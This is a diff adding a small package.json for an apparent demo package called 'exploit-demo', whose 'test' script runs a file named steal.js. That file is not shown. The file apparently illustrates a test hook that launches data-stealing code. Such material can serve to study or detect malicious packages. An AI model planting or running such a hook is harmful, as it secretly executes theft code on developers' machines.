@@ -1,0 +1,7 @@
+{
+  "name": "exploit-demo",
+  "version": "1.0.0",
+  "scripts": {
+    "test": "node steal.js"
+  }
+}
